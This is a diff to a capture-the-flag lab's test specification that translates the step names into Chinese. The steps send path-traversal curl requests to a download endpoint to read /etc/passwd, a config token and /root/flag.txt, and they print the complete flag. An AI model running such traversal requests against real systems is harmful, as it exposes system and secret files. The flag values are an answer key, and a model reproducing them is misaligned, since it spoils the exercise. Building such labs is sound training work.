@@ -63,22 +63,22 @@ topology:
 
 test:
   steps:
-    - name: "Web application responds"
+    - name: "Web 应用正常响应"
       command: "curl -s -o /dev/null -w '%{http_code}' http://{target.webapp}/"
       expect: "200"
 
-    - name: "Path traversal reads /etc/passwd"
+    - name: "路径遍历读取 /etc/passwd"
       command: "curl -s 'http://{target.webapp}/download?file=../../../etc/passwd' | grep -c root"
       expect: "1"
 
-    - name: "Extract token 1 from application config"
+    - name: "从应用配置提取令牌 1"
       command: "curl -s 'http://{target.webapp}/download?file=../config/token.conf' | grep -o 'token=[a-z0-9_]*' | sed 's/token=//'"
       expect: "p4th"
 
-    - name: "Extract token 2 from /root/flag.txt"
+    - name: "从 /root/flag.txt 提取令牌 2"
       command: "curl -s 'http://{target.webapp}/download?file=../../../root/flag.txt'"
       expect: "tr4v3rs3d"
 
-    - name: "Verify complete flag"
+    - name: "验证完整 Flag"
       command: "echo 'OCR{p4th_tr4v3rs3d}'"
       expect: "OCR{p4th_tr4v3rs3d}"
